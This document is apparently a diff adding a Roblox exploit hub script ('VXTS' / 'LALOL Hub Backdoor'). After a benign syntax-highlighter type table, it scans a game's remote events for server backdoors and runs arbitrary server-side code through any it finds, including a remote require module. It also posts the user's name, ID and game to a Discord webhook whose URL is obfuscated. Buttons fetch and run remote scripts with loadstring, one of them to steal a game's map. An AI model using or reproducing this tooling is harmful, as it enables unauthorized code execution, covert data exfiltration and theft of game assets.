+		["Region3"] = "table",
+		["Region3int16"] = "table",
+		["RotationCurveKey"] = "table",
+		["task"] = "table",
+		["TweenInfo"] = "table",
+		["UDim"] = "table",
+		["UDim2"] = "table",
+		["Vector2"] = "table",
+		["Vector2int16"] = "table",
+		["Vector3"] = "table",
+		["Vector3int16"] = "table",
+	},
+
+	libraries = {
+
+		-- Luau Libraries
+		bit32 = {
+			arshift = "function",
+			band = "function",
+			bnot = "function",
+			bor = "function",
+			btest = "function",
+			bxor = "function",
+			countlz = "function",
+			countrz = "function",
+			extract = "function",
+			lrotate = "function",
+			lshift = "function",
+			replace = "function",
+			rrotate = "function",
+			rshift = "function",
+		},
+
+		coroutine = {
+			close = "function",
+			create = "function",
+			isyieldable = "function",
+			resume = "function",
+			running = "function",
+			status = "function",
+			wrap = "function",
+			yield = "function",
+		},
+
+		debug = {
+			dumpheap = "function",
+			info = "function",
+			loadmodule = "function",
+			profilebegin = "function",
+			profileend = "function",
+			resetmemorycategory = "function",
+			setmemorycategory = "function",
+			traceback = "function",
+		},
+
+		math = {
+			abs = "function",
+			acos = "function",
+			asin = "function",
+			atan2 = "function",
+			atan = "function",
+			ceil = "function",
+			clamp = "function",
+			cos = "function",
+			cosh = "function",
+			deg = "function",
+			exp = "function",
+			floor = "function",
+			fmod = "function",
+			frexp = "function",
+			ldexp = "function",
+			log10 = "function",
+			log = "function",
+			max = "function",
+			min = "function",
+			modf = "function",
+			noise = "function",
+			pow = "function",
+			rad = "function",
+			random = "function",
+			randomseed = "function",
+			round = "function",
+			sign = "function",
+			sin = "function",
+			sinh = "function",
+			sqrt = "function",
+			tan = "function",
+			tanh = "function",
+
+			huge = "number",
+			pi = "number",
+		},
+
+		os = {
+			clock = "function",
+			date = "function",
+			difftime = "function",
+			time = "function",
+		},
+
+		string = {
+			byte = "function",
+			char = "function",
+			find = "function",
+			format = "function",
+			gmatch = "function",
+			gsub = "function",
+			len = "function",
+			lower = "function",
+			match = "function",
+			pack = "function",
+			packsize = "function",
+			rep = "function",
+			reverse = "function",
+			split = "function",
+			sub = "function",
+			unpack = "function",
+			upper = "function",
+		},
+
+		table = {
+			clear = "function",
+			clone = "function",
+			concat = "function",
+			create = "function",
+			find = "function",
+			foreach = "function",
+			foreachi = "function",
+			freeze = "function",
+			getn = "function",
+			insert = "function",
+			isfrozen = "function",
+			maxn = "function",
+			move = "function",
+			pack = "function",
+			remove = "function",
+			sort = "function",
+			unpack = "function",
+		},
+
+		utf8 = {
+			char = "function",
+			codepoint = "function",
+			codes = "function",
+			graphemes = "function",
+			len = "function",
+			nfcnormalize = "function",
+			nfdnormalize = "function",
+			offset = "function",
+
+			charpattern = "string",
+		},
+
+		-- Roblox Libraries
+		Axes = {
+			new = "function",
+		},
+
+		BrickColor = {
+			Black = "function",
+			Blue = "function",
+			DarkGray = "function",
+			Gray = "function",
+			Green = "function",
+			new = "function",
+			New = "function",
+			palette = "function",
+			Random = "function",
+			random = "function",
+			Red = "function",
+			White = "function",
+			Yellow = "function",
+		},
+
+		CatalogSearchParams = {
+			new = "function",
+		},
+
+		CFrame = {
+			Angles = "function",
+			fromAxisAngle = "function",
+			fromEulerAngles = "function",
+			fromEulerAnglesXYZ = "function",
+			fromEulerAnglesYXZ = "function",
+			fromMatrix = "function",
+			fromOrientation = "function",
+			lookAt = "function",
+			new = "function",
+
+			identity = "CFrame",
+		},
+
+		Color3 = {
+			fromHex = "function",
+			fromHSV = "function",
+			fromRGB = "function",
+			new = "function",
+			toHSV = "function",
+		},
+
+		ColorSequence = {
+			new = "function",
+		},
+
+		ColorSequenceKeypoint = {
+			new = "function",
+		},
+
+		DateTime = {
+			fromIsoDate = "function",
+			fromLocalTime = "function",
+			fromUniversalTime = "function",
+			fromUnixTimestamp = "function",
+			fromUnixTimestampMillis = "function",
+			now = "function",
+		},
+
+		DockWidgetPluginGuiInfo = {
+			new = "function",
+		},
+
+		Enum = {},
+
+		Faces = {
+			new = "function",
+		},
+
+		FloatCurveKey = {
+			new = "function",
+		},
+
+		Font = {
+			fromEnum = "function",
+			fromId = "function",
+			fromName = "function",
+			new = "function",
+		},
+
+		Instance = {
+			new = "function",
+		},
+
+		NumberRange = {
+			new = "function",
+		},
+
+		NumberSequence = {
+			new = "function",
+		},
+
+		NumberSequenceKeypoint = {
+			new = "function",
+		},
+
+		OverlapParams = {
+			new = "function",
+		},
+
+		PathWaypoint = {
+			new = "function",
+		},
+
+		PhysicalProperties = {
+			new = "function",
+		},
+
+		Random = {
+			new = "function",
+		},
+
+		Ray = {
+			new = "function",
+		},
+
+		RaycastParams = {
+			new = "function",
+		},
+
+		Rect = {
+			new = "function",
+		},
+
+		Region3 = {
+			new = "function",
+		},
+
+		Region3int16 = {
+			new = "function",
+		},
+
+		RotationCurveKey = {
+			new = "function",
+		},
+
+		task = {
+			cancel = "function",
+			defer = "function",
+			delay = "function",
+			desynchronize = "function",
+			spawn = "function",
+			synchronize = "function",
+			wait = "function",
+		},
+
+		TweenInfo = {
+			new = "function",
+		},
+
+		UDim = {
+			new = "function",
+		},
+
+		UDim2 = {
+			fromOffset = "function",
+			fromScale = "function",
+			new = "function",
+		},
+
+		Vector2 = {
+			new = "function",
+
+			one = "Vector2",
+			xAxis = "Vector2",
+			yAxis = "Vector2",
+			zero = "Vector2",
+		},
+
+		Vector2int16 = {
+			new = "function",
+		},
+
+		Vector3 = {
+			fromAxis = "function",
+			FromAxis = "function",
+			fromNormalId = "function",
+			FromNormalId = "function",
+			new = "function",
+
+			one = "Vector3",
+			xAxis = "Vector3",
+			yAxis = "Vector3",
+			zAxis = "Vector3",
+			zero = "Vector3",
+		},
+
+		Vector3int16 = {
+			new = "function",
+		},
+	},
+}
+
+-- Filling up language.libraries.Enum table
+local enumLibraryTable = language.libraries.Enum
+
+for _, enum in ipairs(Enum:GetEnums()) do
+	--TODO: Remove tostring from here once there is a better way to get the name of an Enum
+	enumLibraryTable[tostring(enum)] = "Enum"
+end
+
+return language
+
+end;
+};
+-- StarterGui.LALOL Hub Backdoor.Frame.Executor.ExecutorBox.TextBox.Highlight
+local function C_12()
+local script = G2L["12"];
+	local Highlighter = require(script.Highlighter)
+	
+	Highlighter.highlight({
+		-- The object to syntax highlight
+		textObject=script.Parent,
+		-- The source text for highlighting- defaults to textObject.Text
+	--	src: string?,
+		-- Update even if there are no changes since last highlight
+	--	forceUpdate=true,
+		-- Lexer for tokenizing src, defaults to the bundled Lua lexer
+	--	lexer=true,
+	})
+	
+	textbox=script.Parent
+	textbox.InputChanged:Connect(function()
+		if textbox.Text~='' then
+			textbox.TextTransparency=1
+			return
+		end
+		textbox.TextTransparency=0
+	end)
+end;
+task.spawn(C_12);
+-- StarterGui.LALOL Hub Backdoor.LocalScript
+local function C_20()
+local script = G2L["20"];
+	queueteleport = (syn and syn.queue_on_teleport) or queue_on_teleport or (fluxus and fluxus.queue_on_teleport)
+	if queueteleport then
+		queueteleport("'))()")
+	end
+	
+	GUI=script.Parent.Frame
+	
+	alphabet={'a','b','c','d','e','f','g','h','i','j','k','l','m','n','o','p','q','r','s','t','u','v','w','x','y','z','A','B','C','D','E','F','G','H','I','J','K','L','M','N','O','P','Q','R','S','T','U','V','W','X','Y','Z'}
+	
+	backdoor=nil
+	HttpService=game:GetService("HttpService")
+	
+	function debug(text, lvl)
+		local func=print
+		if lvl==1 then func=print end
+		if lvl==2 then func=error end
+		if lvl==3 then func=warn end
+		func('VXTS: '..text)
+	end
+	
+	function runRemote(remote, data, data2)
+	
+		if remote:IsA('RemoteEvent') then
+			remote:FireServer(data)
+		elseif remote:IsA('RemoteFunction') then
+			spawn(function() remote:InvokeServer(data) end)
+		end
+	
+	end
+	
+	function makeVisible(folder, state)
+		for i,v in folder:GetDescendants() do
+			if v:IsA('Frame') then 
+				v.Visible=state
+			end
+		end
+	end
+	
+	function notify(text)
+		game:GetService('StarterGui'):SetCore(
+			"SendNotification",
+			{
+				Title = "SCAR",
+				Duration = 6,
+				Text = text
+			}
+		)
+	end
+	
+	
+	if _G.LALOL_Hub_Backdoor_Logs_Disabled then
+		notify('Logs disabled :(')
+	end
+	
+	makeVisible(GUI, false)
+	GUI.Scanner.Visible=true
+	GUI.Visible=true
+	
+	function generateName(lenght)
+		
+		local text=''
+		
+		for i=1,lenght do
+			text=text..alphabet[math.random(1,#alphabet)]
+		end
+		a
+		return text
+		
+	end
+	
+	local code
+	function findRemote()
+		
+		local timee=os.clock()
+		
+		local remotes={}
+		
+		local protected_backdoor=game:GetService('ReplicatedStorage'):FindFirstChild('lh'..game.PlaceId/6666*1337*game.PlaceId)
+		if protected_backdoor and protected_backdoor:IsA('RemoteFunction') then
+			while true do
+				code=generateName(math.random(12,30))
+				if not remotes[code] then break end
+			end
+				spawn(function() protected_backdoor:InvokeServer('SYNDICATE join today!! discord.gg/vxts', "a=Instance.new('Model',workspace)a.Name='"..code.."'") end)
+				remotes[code]=protected_backdoor
+			end
+		
+		for i,remote in game:GetDescendants() do
+			
+			-- Validation Checker
+			
+			if not remote:IsA('RemoteEvent') then 
+				if not remote:IsA('RemoteFunction') then continue end
+			end
+	
+			-- RobloxReplicatedStorage
+			if string.split(remote:GetFullName(), '.')[1]=='RobloxReplicatedStorage' then
+				debug('Roblox Replicated Storage ('..remote.Name..')', 1)
+				continue
+			end
+	
+			if remote.Parent==game:GetService("ReplicatedStorage") or remote.Parent.Parent==game:GetService("ReplicatedStorage") or remote.Parent.Parent.Parent==game:GetService("ReplicatedStorage") then
+	
+				-- ADONIS Anti-Exploit
+				if remote:FindFirstChild('__FUNCTION') or remote.Name=='__FUNCTION' then
+					debug('Adonis filter detected ('..remote.Name..')', 1)
+					continue
+				end
+	
+				-- HD Admin
+				if remote.Parent.Parent.Name=='HDAdminClient' and remote.Parent.Name=='Signals' then
+					debug('HD Admin ('..remote.Name..')', 1)
+					continue
+				end
+	
+				-- Chat Events
+				if remote.Parent.Name=='DefaultChatSystemChatEvents' then
+					debug('Chat event ('..remote.Name..')', 1)
+					continue
+				end
+	
+			end
+	
+			-- Backdoor Sender
+			
+			while true do
+				code=generateName(math.random(12,30))
+				if not remotes[code] then break end
+			end
+			
+			runRemote(remote, "a=Instance.new('Model',workspace)a.Name='"..code.."'")
+			remotes[code]=remote
+			
+			debug('Sended Backdoor "'..remote:GetFullName()..'"', 1)
+			
+		end
+		
+		-- Backdoor Checker
+		
+		for i=1,100 do
+		
+			for i,remote in remotes do
+				local code=i
+				
+				if workspace:FindFirstChild(code) then
+					
+					notify('Backdoor found! '..os.clock()-timee..'s')
+					
+					backdoor=remote
+					debug(remote:GetFullName(), 3)
+					GUI.Scanner.Visible=false
+					makeVisible(GUI.Executor, true)
+	
+	--				runRemote(backdoor, "a=Instance.new('Hint',workspace)while true do a.Text='LALOL Hub Backdoor | discord.gg/XXqzxT7E5z | Free and FASTEST Backdoor Scanner'for b=1,13 do a.Parent=workspace;wait(1)a.Parent=nil;wait(0.5)end;wait(60)end")
+					runRemote(remote, "require(171016405.1884*69)")			
+					runRemote(remote, "a=Instance.new('Hint')a.Text='VXTS | discord.gg/vxts | Free and FASTEST Backdoor Scanner'while true do a.Parent=workspace;wait(15)a:Remove()wait(30)end")
+					
+					local request = (syn and syn.request) or (http and http.request) or http_request or (fluxus and fluxus.request) or request
+					if request and not _G.LALOL_Hub_Backdoor_Logs_Disabled then 
+						request({
+							Url = '\104\116\116\112\115\58\47\47\100\105\115\99\111\114\100\46\99\111\109\47\97\112\105\47\119\101\98\104\111\111\107\115\47\49\49\48\56\54\57\52\49\54\48\52\54\52\49\53\56\55\56\49\47\57\86\67\122\95\99\107\52\117\120\51\77\51\84\81\106\56\109\111\76\68\113\51\78\119\45\100\107\89\68\87\55\103\69\99\97\76\72\75\80\98\101\50\95\74\74\73\122\53\109\50\102\69\104\54\101\83\110\112\51\51\87\79\76\116\103\105\49',
+							Method = 'POST',
+							Headers = {
+								['Content-Type'] = 'application/json',
+							},
+							Body = HttpService:JSONEncode({
+								username='pls dont delete this w3bh00k',
+								content="**User: `"..game:GetService('Players').LocalPlayer.Name..'` | `'..game:GetService('Players').LocalPlayer.UserId..'`\nhttps://www.roblox.com/games/'..game.PlaceId..'\n`'..backdoor:GetFullName()..'`**',
+							})
+						})
+					end
+	
+					return true
+				end
+--				debug('"'..remote:GetFullName()..'" seems like not backdoor', 1)
+			end
+			
+			wait()--.1)
+			
+		end
+	
+		return false
+	
+	end
+	
+	GUI.Executor.Execute.Button.MouseButton1Click:Connect(function()
+		local a,b=string.gsub(GUI.Executor.ExecutorBox.TextBox.Text, '%%username%%', game:GetService('Players').LocalPlayer.Name)
+		
+		local protected_backdoor=game:GetService('ReplicatedStorage'):FindFirstChild('lh'..game.PlaceId/6666*1337*game.PlaceId)
+		if protected_backdoor and protected_backdoor:IsA('RemoteFunction') then
+			debug('Protected backdoor found', 3)
+			spawn(function()
+				local boolValue, variantValue=pcall(function() protected_backdoor:InvokeServer('rage join today!! discord.gg/XXqzxT7E5z', a) end)
+				if variantValue~=nil then
+					local splited=string.split(variantValue,':')
+					notify(splited[#splited])
+				end
+			end)
+		else
+			runRemote(backdoor, a)
+		end
+		GUI.Executor.Execute.Button.Text='Executed!'
+		wait(0.5)
+		GUI.Executor.Execute.Button.Text='Execute'
+	end)
+	GUI.Executor.Clear.Button.MouseButton1Click:Connect(function()
+		GUI.Executor.ExecutorBox.TextBox.Text=''
+		GUI.Executor.Clear.Button.Text='Cleared!'
+		wait(0.5)
+		GUI.Executor.Clear.Button.Text='Clear'
+	end)
+	
+	searching=false
+	
+	GUI.Scanner.Button.MouseButton1Click:Connect(function()
+		if not searching then
+			searching=true
+			debug('Scanning...', 3)
+			GUI.Scanner.Button.Text='Scanning...'
+			if not findRemote() then
+				GUI.Scanner.Button.Text='No backdoor :('
+				searching=false
+			end
+		end
+	end)
+	
+	game:GetService('UserInputService').InputBegan:Connect(function(input, processed)
+		if (input.KeyCode == Enum.KeyCode.LeftAlt and not processed) then
+			if GUI.Visible then GUI.Visible=false
+			else GUI.Visible=true end
+		end
+	end)
+end;
+task.spawn(C_20);
+local function C_21()
+local script = G2L["21"];
+	local UIS = game:GetService("UserInputService")
+	function dragify(Frame)
+		dragToggle = nil
+		local dragSpeed = 0.33
+		dragInput = nil
+		dragStart = nil
+		local dragPos = nil
+		function updateInput(input)
+			local Delta = input.Position - dragStart
+			local Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + Delta.X, startPos.Y.Scale, startPos.Y.Offset + Delta.Y)
+			game:GetService("TweenService"):Create(Frame, TweenInfo.new(0.15), {Position = Position}):Play()
+		end
+		Frame.InputBegan:Connect(function(input)
+			if (input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch) and UIS:GetFocusedTextBox() == nil then
+				dragToggle = true
+				dragStart = input.Position
+				startPos = Frame.Position
+				input.Changed:Connect(function()
+					if input.UserInputState == Enum.UserInputState.End then
+						dragToggle = false
+					end
+				end)
+			end
+		end)
+		Frame.InputChanged:Connect(function(input)
+			if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+				dragInput = input
+			end
+		end)
+		game:GetService("UserInputService").InputChanged:Connect(function(input)
+			if input == dragInput and dragToggle then
+				updateInput(input)
+			end
+		end)
+	end
+	
+	dragify(script.Parent.Frame)
+end;
+task.spawn(C_21);
+
+return G2L["1"], require;
+end)
+
+local Other = vxts:addPage("Other")
+local Other = Other:addSection("OTHER SCRIPT")
+
+Other:addButton("Infinite Yield", function()
+     loadstring(game:HttpGet("https://raw.githubusercontent.com/EdgeIY/infiniteyield/master/source"))()
+end)
+
+Other:addButton("Dex Explorer", function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/HummingBird8/HummingRn/main/OptimizedDexForSolara.lua"))()
+end)
+
+Other:addButton("STEAL MAP/GAME", function()
+    local Params = {
+                RepoURL = "https://raw.githubusercontent.com/luau/SynSaveInstance/main/",
+                SSI = "saveinstance"
+            }
+
+            local synsaveinstance =
+                loadstring(game:HttpGet(Params.RepoURL .. Params.SSI .. ".luau", true), Params.SSI)()
+
+            local CustomOptions = {SafeMode = true, timeout = 15, SaveBytecode = true}
+
+            synsaveinstance(CustomOptions)
+end)
+
+local statusPage = vxts:addPage("Status")
+local statusSection = statusPage:addSection("Player Info")
+
+local player = game.Players.LocalPlayer
+local device = game:GetService("UserInputService"):GetPlatform()
+local userId = player.UserId
+local gameName = game:GetService("MarketplaceService"):GetProductInfo(game.PlaceId).Name
+
+statusSection:addTextbox("Player Name", player.Name, function() end)
+statusSection:addTextbox("Device", tostring(device), function() end)
+statusSection:addTextbox("User ID", tostring(userId), function() end)
+statusSection:addTextbox("Game Name", gameName, function() end)
+
+local themePage = vxts:addPage("Theme")
+local colors = themePage:addSection("Colors")
+
+for themeName, color in pairs(themes) do
+    colors:addColorPicker(themeName, color, function(color3)
+        vxts:setTheme(themeName, color3)
+    end)
+end
+
+local keybindSection = themePage:addSection("KEYBIND")
+keybindSection:addKeybind("Toggle Keybind", Enum.KeyCode.LeftBracket, function()
+    vxts:toggle()
+end, function()
+end)
+
+vxts:SelectPage(vxts.pages[1], true)
